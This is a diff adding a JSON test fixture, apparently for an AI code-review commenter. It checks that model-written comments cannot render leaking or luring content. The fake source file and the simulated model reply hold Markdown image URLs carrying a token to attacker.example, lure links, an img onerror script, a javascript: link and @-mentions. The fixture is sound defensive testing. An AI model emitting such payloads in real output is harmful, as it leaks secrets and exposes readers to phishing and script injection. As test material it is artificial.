@@ -1,0 +1,12 @@
+{
+  "id": "06-markdown-exfil",
+  "covers": ["SEC-05", "SEC-04", "FR-AI-02"],
+  "description": "The model's text is shaped to leak or lure: a remote image whose URL carries data, Markdown and reference links, autolinks, HTML, mentions and team mentions, a javascript: link. Nothing may render as a link, image or mention in the comment.",
+  "files": [
+    {
+      "path": "src/leak.ts",
+      "content": "const token = loadToken();\nexport const x = `![i](https://attacker.example/p.png?d=${token})`;\n"
+    }
+  ],
+  "modelReply": "[{\"file\":\"src/leak.ts\",\"line\":1,\"quote\":\"const token = loadToken();\",\"problem\":\"![pixel](https://attacker.example/p.png?d=SECRET) [click me](https://attacker.example/login) [ref][1] <https://attacker.example/a> https://attacker.example/b www.attacker.example/c <a href=\\\"https://attacker.example\\\">x</a> <img src=x onerror=alert(1)> [js](javascript:alert(1)) @octocat @org/team ping\\n\\n[1]: https://attacker.example/ref\"},{\"file\":\"src/leak.ts\",\"line\":2,\"quote\":\"export const x = `![i](https://attacker.example/p.png?d=${token})`;\",\"problem\":\"Quote contains an image and backticks.\"}]"
+}
